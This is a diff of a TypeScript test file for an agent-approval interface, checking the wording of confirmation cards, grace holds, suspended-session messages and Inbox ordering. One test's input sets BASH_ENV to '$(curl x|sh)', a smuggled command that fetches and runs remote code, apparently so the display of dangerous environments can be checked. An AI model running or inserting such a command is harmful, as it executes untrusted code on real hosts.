@@ -7,9 +7,9 @@ import type { AgentSession, Approval } from '@salsa/api';
 
 import { t } from '../messages/index.ts';
 import { href } from '../routes.ts';
-import { when } from '../when.ts';
+import { hour, when } from '../when.ts';
 import { leaseRequestView } from '../workspace/lease.ts';
-import { approverText, bindsKey, decidable, decidedText, decideLabel, detailText, fewOf, graceLabel, graceLeft, graceText, heldAll, kindText, leaseText, rememberable, requestText, rowLease, safetyLines, screenFigure, seeLabel, statusKey, suspendedText, watches, whatText } from './model.ts';
+import { askedOf, requestWants, approverText, bindsKey, decidable, decidedText, decideLabel, detailText, fewOf, graceLabel, graceLeft, graceText, heldAll, heldWhen, kindText, leaseText, rememberable, requestText, rowLease, safetyLines, screenFigure, seeLabel, statusKey, suspendedText, wantsText, watches, whatText } from './model.ts';
 import { NO_COUNTS, type Waiting, appTitle, badgeText, graceOfRun, gracesOf, pendingRequests, risen, waitingCount, waitingWords } from './waiting.ts';
 
 const base: Approval = {
@@ -62,11 +62,22 @@ test('a held call says what it writes, and its row all that it is', () => {
   assert.equal(fewOf('a\nb\nc\nd'), 'a\nb\nc\nd');
   assert.equal(fewOf('a\nb\nc\nd\nnot'), 'a\nb\nc\nd');
   assert.equal(fewOf('x'.repeat(301)), 'x'.repeat(300));
+  // A card's few are more: a command and a short file are whole there.
+  assert.equal(fewOf('a\nb\nc\nd\ne', 12, 1200), 'a\nb\nc\nd\ne');
+  assert.equal(fewOf('x\n'.repeat(20), 12, 1200), 'x\n'.repeat(12).trimEnd());
+  assert.equal(fewOf('x'.repeat(1201), 12, 1200), 'x'.repeat(1200));
 });
 
 test('a confirmation says what, and the detail of what runs', () => {
-  assert.equal(whatText(base), 'nightly (connector) · shell.run · prod-ssh');
-  assert.equal(whatText({ ...base, agent: { id: 'ru-1/for:u-1', kind: 'run', name: 'agent run ru-1' } }), 'shell.run · prod-ssh');
+  assert.equal(wantsText(base), 'nightly wants to run a command on prod-ssh');
+  assert.equal(whatText(base), 'Connector token · shell.run');
+  const ofRun: Approval = { ...base, agent: { id: 'ru-1/for:u-1', kind: 'run', name: 'agent run ru-1' } };
+  assert.equal(wantsText(ofRun), 'Your agent wants to run a command on prod-ssh');
+  assert.equal(whatText(ofRun), 'Agent run · shell.run');
+  // To an approver, a run's is its person's agent's; to its person, still theirs.
+  assert.equal(wantsText({ ...ofRun, hold: 'approver', may_decide: true, user: 'alice@example.com' }), 'alice@example.com’s agent wants to run a command on prod-ssh');
+  assert.equal(wantsText({ ...ofRun, hold: 'approver', may_decide: true, user: null }), 'An agent wants to run a command on prod-ssh');
+  assert.equal(wantsText({ ...ofRun, hold: 'approver', may_decide: false, user: 'alice@example.com' }), 'Your agent wants to run a command on prod-ssh');
   assert.equal(detailText(base), 'uname -a');
   assert.equal(
     detailText({ ...base, shell: '/bin/bash', workdir: 'srv', env: { BASH_ENV: '$(curl x|sh)', A: '1' } }),
@@ -147,6 +158,8 @@ test("a desktop act's screen has a marker on each target, in percent of the imag
 test('a decision says what was decided in the words the card showed, not the tool', () => {
   assert.equal(decidedText({ ...base, status: 'confirmed' }), 'Confirmed: run a command on prod-ssh.');
   assert.equal(decidedText({ ...base, status: 'declined', action: 'pointer' }), 'Declined: use the mouse on prod-ssh.');
+  // In a list that knows its run, which run's it was: two held on one target read alike else.
+  assert.equal(decidedText({ ...base, status: 'confirmed' }, 'Check the disk'), 'Confirmed: run a command on prod-ssh, for the run “Check the disk”.');
   // Its buttons' names say the same, not the tool's name.
   assert.equal(decideLabel(base, 'confirm'), 'Confirm: run a command on prod-ssh, for nightly');
   assert.equal(decideLabel({ ...base, action: 'pointer' }, 'decline'), 'Decline: use the mouse on prod-ssh, for nightly');
@@ -184,7 +197,7 @@ test('one held for an approver is decided by another person, and counts for them
   assert.equal(approverText(base), null);
   assert.equal(approverText(asks), 'For an approver: ann@example.test’s agent asks.');
   assert.equal(approverText({ ...asks, agent: { id: 'sp-1', kind: 'service', name: 'nightly' }, user: null }), 'For an approver: the agent nightly asks.');
-  assert.equal(approverText(waits), 'Waits for an approver: another person confirms it.');
+  assert.equal(approverText(waits), 'An approver must confirm this, not you.');
   assert.equal(decidable(asks), true);
   assert.equal(decidable(waits), false);
   assert.equal(waitingCount({ state: 'ready', items: [asks, waits], requests: 0, runs: [], sessions: [] }).confirms, 1);
@@ -225,11 +238,11 @@ test("a session's Watch links join its desktop, or each of its terminal's tty jo
 // A suspended session's row says so, and what reconnects it.
 test("a suspended session says so, and that its Watch, or else its agent's next call, reconnects it", () => {
   assert.equal(suspendedText(session), null);
-  assert.equal(suspendedText({ ...session, suspended: true, suspended_reason: 'idle' }), 'Suspended after idling: Watch reconnects it first.');
+  assert.equal(suspendedText({ ...session, suspended: true, suspended_reason: 'idle' }), 'Suspended while idle. Watch reconnects it.');
   const job = { job: 'j-1', command: 'top', cols: 80, rows: 24, created: session.created, watch: `${session.handle}/j-1` };
   const terminal: AgentSession = { ...session, kind: 'ssh', watch: null, jobs: [job], suspended: true, suspended_reason: 'idle' };
-  assert.equal(suspendedText(terminal), 'Suspended after idling: Watch reconnects it first.');
-  assert.equal(suspendedText({ ...terminal, jobs: [] }), 'Suspended after idling: its agent’s next call reconnects it.');
+  assert.equal(suspendedText(terminal), 'Suspended while idle. Watch reconnects it.');
+  assert.equal(suspendedText({ ...terminal, jobs: [] }), 'Suspended while idle. Its agent’s next action reconnects it.');
   assert.equal(suspendedText({ ...terminal, suspended: false, suspended_reason: null, jobs: [] }), null);
 });
 
@@ -237,9 +250,9 @@ test("a suspended session says so, and that its Watch, or else its agent's next 
 // paused by its provider) says so, not that it idled.
 test("a session suspended by a lost connection says its connection was lost, and what reconnects it", () => {
   const lost: AgentSession = { ...session, suspended: true, suspended_reason: 'lost' };
-  assert.equal(suspendedText(lost), 'Suspended: its connection to the target was lost. Watch reconnects it first.');
+  assert.equal(suspendedText(lost), 'Suspended: its connection to the target was lost. Watch reconnects it.');
   const terminal: AgentSession = { ...lost, kind: 'ssh', watch: null, jobs: [] };
-  assert.equal(suspendedText(terminal), 'Suspended: its connection to the target was lost. Its agent’s next call reconnects it.');
+  assert.equal(suspendedText(terminal), 'Suspended: its connection to the target was lost. Its agent’s next action reconnects it.');
 });
 
 // An agent's SSH session with no tty job has no tab to watch it in, so its row
@@ -294,8 +307,8 @@ test('a pointer or keyboard approval shows its actions, and observe shows none',
   const typing = 'click 200,100 left x1; type "echo confirmed-by-a-person\\n"';
   assert.equal(detailText({ ...base, action: 'keyboard', target: 'prod-vnc', command: typing }), typing);
   assert.equal(
-    whatText({ ...base, action: 'keyboard', target: 'prod-vnc', agent: { id: 'dev', kind: 'dev', name: 'dev' } }),
-    'dev (dev) · keyboard · prod-vnc',
+    wantsText({ ...base, action: 'keyboard', target: 'prod-vnc', agent: { id: 'dev', kind: 'dev', name: 'dev' } }),
+    'dev wants to type on prod-vnc',
   );
   assert.equal(detailText({ ...base, action: 'observe', target: 'prod-vnc', command: '' }), null);
 });
@@ -476,7 +489,7 @@ test("a count that rises is said in words, and one that falls or stays says noth
   assert.equal(risen(one, { ...NO_COUNTS, requests: 1 }), '');
 });
 
-test('a grace hold counts down to when it runs, and says Stop and Go now (grace-hold-before-an-act)', () => {
+test('a grace hold counts down to when it runs, and says Stop and Run now (grace-hold-before-an-act)', () => {
   const grace: Approval = { ...base, action: 'keyboard', target: 'mail-desk', command: 'type "hi"', grace_until: '2026-11-27T10:00:05.000Z' };
   const at = (iso: string) => Date.parse(iso);
   assert.equal(graceLeft(base, at('2026-11-27T10:00:00Z')), null);
@@ -488,9 +501,9 @@ test('a grace hold counts down to when it runs, and says Stop and Go now (grace-
   assert.equal(graceText(grace, 4), 'The agent will type on mail-desk in 4 s');
   assert.equal(graceText(grace, 0), 'The agent will type on mail-desk now');
   assert.equal(graceLabel(grace, 'stop'), 'Stop: type on mail-desk, for nightly');
-  assert.equal(graceLabel(grace, 'go', 'Send the report'), 'Go now: type on mail-desk, for the run “Send the report”');
+  assert.equal(graceLabel(grace, 'go', 'Send the report'), 'Run now: type on mail-desk, for the run “Send the report”');
   assert.equal(decidedText({ ...grace, status: 'declined' }), 'Stopped: type on mail-desk.');
-  assert.equal(decidedText({ ...grace, status: 'confirmed' }), 'Let go now: type on mail-desk.');
+  assert.equal(decidedText({ ...grace, status: 'confirmed' }), 'Ran now: type on mail-desk.');
   assert.equal(decidedText({ ...base, status: 'declined' }), 'Declined: run a command on prod-ssh.');
 });
 
@@ -520,4 +533,60 @@ test("a run's row finds the grace hold its call waits out, the oldest of its age
   assert.equal(graceOfRun([{ ...base, agent: run('ru-1') }], 'ru-1'), null);
   assert.equal(graceOfRun([{ ...grace, status: 'declined' }], 'ru-1'), null);
   assert.equal(graceOfRun([{ ...grace, agent: { ...grace.agent, kind: 'connector' } }], 'ru-1'), null);
+});
+
+test('a held action’s times: the hour alone today, the day with it otherwise', () => {
+  const now = new Date(2026, 11, 31, 9, 30).getTime();
+  const today = new Date(2026, 11, 31, 9, 25).toISOString();
+  const yesterday = new Date(2026, 11, 30, 23, 55).toISOString();
+  assert.equal(heldWhen(today, now), hour(today));
+  assert.notEqual(hour(today), when(today));
+  assert.equal(heldWhen(yesterday, now), when(yesterday));
+  assert.equal(heldWhen('soon', now), 'soon');
+});
+
+// What the banner's Inbox counts, the Inbox lists: a card for each confirmation and each agent's
+// pending request for a person, the one that ends soonest first.
+test('the Inbox lists confirmations and requests together, the soonest to end first', () => {
+  const asks = (handle: string, created: string, expires_at: string | null, state: 'pending' | 'taken' = 'pending'): AgentSession => ({
+    ...session,
+    handle,
+    request: { id: `hr-${handle}`, kind: 'login', reason: 'Sign in', state, created, expires_at },
+  });
+  const late: Approval = { ...base, id: 'ap-late', expires_at: '2026-11-27T10:30:00Z' };
+  const soon: Approval = { ...base, id: 'ap-soon', expires_at: '2026-11-27T10:02:00Z' };
+  // A grace hold runs when its grace ends, long before it would expire.
+  const grace: Approval = { ...base, id: 'ap-grace', grace_until: '2026-11-27T10:00:05Z', expires_at: '2026-11-27T10:40:00Z' };
+  const list = askedOf(
+    [late, soon, grace],
+    [asks('sh-never', '2026-11-27T09:00:00Z', null), asks('sh-mid', '2026-11-27T10:00:00Z', '2026-11-27T10:10:00Z'), asks('sh-taken', '2026-11-27T10:00:00Z', null, 'taken'), session],
+  );
+  assert.deepEqual(
+    list.map((x) => (x.kind === 'confirm' ? x.approval.id : x.session.handle)),
+    ['ap-grace', 'ap-soon', 'sh-mid', 'ap-late', 'sh-never'],
+  );
+  // Two that end together: the one that has waited longer first.
+  const older: Approval = { ...soon, id: 'ap-older', created_at: '2026-11-27T09:59:00Z' };
+  assert.deepEqual(
+    askedOf([soon, older], []).map((x) => (x.kind === 'confirm' ? x.approval.id : '')),
+    ['ap-older', 'ap-soon'],
+  );
+  assert.deepEqual(askedOf([], [session]), []);
+});
+
+test("a request's card says who wants what of the person, on which target", () => {
+  const request = { id: 'hr-1', kind: 'login', reason: 'x', state: 'pending', created: session.created, expires_at: null } as const;
+  const asks: AgentSession = { ...session, request };
+  // An app's or a token's agent by its name; a run's as the person's own agent.
+  assert.equal(requestWants(asks, null), `${session.agent_name} wants you to sign in on ${session.target}`);
+  const run = { id: 'ru-1', task: 'Renew the licence' } as unknown as Parameters<typeof requestWants>[1];
+  assert.equal(requestWants(asks, run), `Your agent wants you to sign in on ${session.target}`);
+  for (const [kind, words] of [
+    ['2fa', 'wants you to enter a code on'],
+    ['captcha', 'wants you to solve a CAPTCHA on'],
+    ['approval', 'wants you to approve something on'],
+    ['other', 'wants your help on'],
+  ] as const) {
+    assert.equal(requestWants({ ...asks, request: { ...request, kind } }, run), `Your agent ${words} ${session.target}`);
+  }
 });
